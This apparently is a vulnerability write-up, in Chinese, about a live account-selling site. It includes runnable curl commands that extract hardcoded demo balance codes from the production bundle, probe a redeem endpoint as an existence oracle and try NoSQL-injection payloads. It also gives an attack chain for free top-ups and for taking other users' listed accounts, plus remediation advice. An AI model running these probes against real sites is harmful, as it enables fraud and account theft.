@@ -1,0 +1,74 @@
+# py.nerver.cc（NexusVault 号池台）前端硬编码演示余额码 + /api/funds/redeem 存在性 oracle
+
+## 前置
+- 目标为 NexusVault 自营号池/发卡台（Caddy 前置，HTTP/2），前端为 Vite 打包 SPA，API 前缀 `/api/*`，会话 Cookie 名 `nv_session`
+- 零凭据可读前端静态件；`/api/funds/redeem` 需要一枚自建账号（登录后拿 `nv_session`）
+- 必须 `--noproxy '*'` 直连（走平台 mitm 代理会 TLS EOF / 响应改写 → 假阴性）
+- 串行 ≥2s，只做点值抽样，不做区间枚举
+
+## 一、静态泄露：生产 bundle 里的演示余额码
+
+```bash
+H='https://py.nerver.cc'
+curl -sS -k --noproxy '*' "$H/" -o idx.html
+JS=$(grep -oE '/assets/index-[A-Za-z0-9_-]+\.js' idx.html | head -1)   # 实测 /assets/index-1ZBBJQ09.js（284547B）
+curl -sS -k --noproxy '*' "$H$JS" -o app.js
+grep -oE 'NV-DEMO-[0-9]+' app.js | sort -u
+grep -oE '"/api/funds/redeem"[^)]{0,60}' app.js
+```
+
+实测命中：
+- 文案：`演示余额码：NV-DEMO-5000（¥50.00）或 NV-DEMO-10000（¥100.00）`
+- 调用：`redeem:a=>vt("/api/funds/redeem",{code:a})`
+
+即"演示码"被原样打进了生产包，没有做环境裁剪。
+
+## 二、接口分档：四态构成余额码存在性 oracle
+
+```bash
+# 0) 基线：无 Cookie → 401
+curl -sS -k --noproxy '*' -X POST "$H/api/funds/redeem" -H 'Content-Type: application/json' -d '{"code":"X"}' -w '\n[%{http_code} %{size_download}B]\n'
+# 1) 登录（自建账号，非越权）
+curl -sS -k --noproxy '*' -c ck.txt -X POST "$H/api/login" -H 'Content-Type: application/json' \
+  -d '{"username":"<probe_user>","password":"<probe_pass>"}'
+# 2) 空体 → 400「请输入余额码」
+curl -sS -k --noproxy '*' -b ck.txt -X POST "$H/api/funds/redeem" -H 'Content-Type: application/json' -d '{}'
+# 3) 伪码 → 404「余额码无效」；真码 → 409「余额码已被使用」
+for C in ZZZZ-0000-0000-0000 NV-DEMO-5000 NV-DEMO-10000; do
+  curl -sS -k --noproxy '*' -b ck.txt -X POST "$H/api/funds/redeem" -H 'Content-Type: application/json' \
+    -d "{\"code\":\"$C\"}" -w " [$C %{http_code} %{size_download}B]\n"
+done
+```
+
+| 输入 | HTTP | 文案 | 含义 |
+|---|---|---|---|
+| 无 Cookie | 401 | unauthorized | 会话门 |
+| `{}` | 400 | 请输入余额码 | 参数门 |
+| `ZZZZ-0000-0000-0000` | 404 | 余额码无效 | 码不存在 |
+| `NV-DEMO-5000` / `NV-DEMO-10000` | **409** | **余额码已被使用** | **码真实存在但已消耗** |
+| `NV-DEMO-1000 / -20000 / -500 / -100` | 404 | 余额码无效 | 排除"任意 NV-DEMO-* 都回 409" |
+
+补充：`GET /api/me` 返回 `balance_cents: 0`，说明本次未取得免费充值（两个码都已被消耗）。
+
+## 三、注入否定（阴性对照）
+- `{"code":{"$ne":null}}` → 404
+- `{"code":{"$gt":""}}` → 404
+- 以 query 参数传 code → 404
+结论：后端按字符串精确比对，无 NoSQL 注入 / 类型混淆绕过。
+
+## 四、危害链路（若演示码未被消耗）
+1. 用演示码在 `/api/funds/redeem` 零成本充值（`balance_cents` 增加）
+2. 用余额在 `/api/purchase` 下单，取走他人已上架的健康卡（`account.payload`）
+3. 全程只需一枚自建账号，无需支付
+
+## 常见失败原因
+1. **走代理**：`curl: (35) SSL_connect` / 空响应 → 改 `--noproxy '*'`；Python 用 `trust_env=False` 且 `proxies={}`。
+2. **前端 hash 变了**：`/assets/index-*.js` 文件名随构建轮换，必须先 GET 首页再枚举，不要抄死 `index-1ZBBJQ09.js`。
+3. **码已消耗**：只能看到 409，无法闭环充值；此时本条退化"仅泄露演示码字面量 + 存在性 oracle"。
+4. **未带 Cookie**：全部返回 401，看起来像"接口不存在"假阴性。
+5. **把 409 当失败**：409 恰恰是阳性判据（码存在），404 才是"码不存在"。
+
+## 修复建议
+- 前端构建按环境注入，演示码不得进入 production bundle
+- 兑换接口对"码不存在/已使用"返回同一文案与同一状态码，阻断存在性 oracle
+- 演示码改为首次启动时一次性生成并绑定租户，禁止硬编码
